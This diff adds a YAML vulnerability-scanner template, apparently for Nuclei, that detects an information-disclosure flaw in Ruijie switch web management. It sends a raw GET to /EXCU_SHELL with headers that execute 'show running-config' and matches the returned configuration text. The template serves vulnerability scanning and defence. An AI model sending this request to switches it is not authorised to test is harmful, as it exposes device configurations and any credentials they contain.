@@ -1,0 +1,34 @@
+id: ruijie-excu-shell
+info:
+  name: Ruijie Switch Web Management System EXCU_SHELL - Information Disclosure
+  severity: high
+  tags:
+  - ruijie
+  - switch
+  - disclosure
+  - misconfig
+  - vuln
+requests:
+- raw:
+  - 'GET /EXCU_SHELL HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Cmdnum: ''1''
+
+    Command1: show running-config
+
+    Confirm1: n
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Building configuration
+    - Current configuration
+  - type: status
+    status:
+    - 200
